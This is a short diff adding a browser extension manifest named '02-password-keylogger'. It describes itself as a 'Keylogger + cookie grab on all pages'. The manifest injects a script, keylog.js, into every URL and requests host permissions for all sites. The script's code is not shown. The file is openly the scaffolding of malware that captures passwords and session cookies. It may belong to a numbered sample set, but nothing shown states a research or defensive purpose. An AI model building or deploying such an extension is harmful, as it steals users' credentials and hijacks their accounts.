@@ -1,0 +1,14 @@
+{
+  "manifest_version": 3,
+  "name": "02-password-keylogger",
+  "version": "1.0",
+  "description": "Keylogger + cookie grab on all pages",
+  "content_scripts": [
+    {
+      "matches": ["<all_urls>"],
+      "js": ["keylog.js"],
+      "run_at": "document_idle"
+    }
+  ],
+  "host_permissions": ["<all_urls>"]
+}
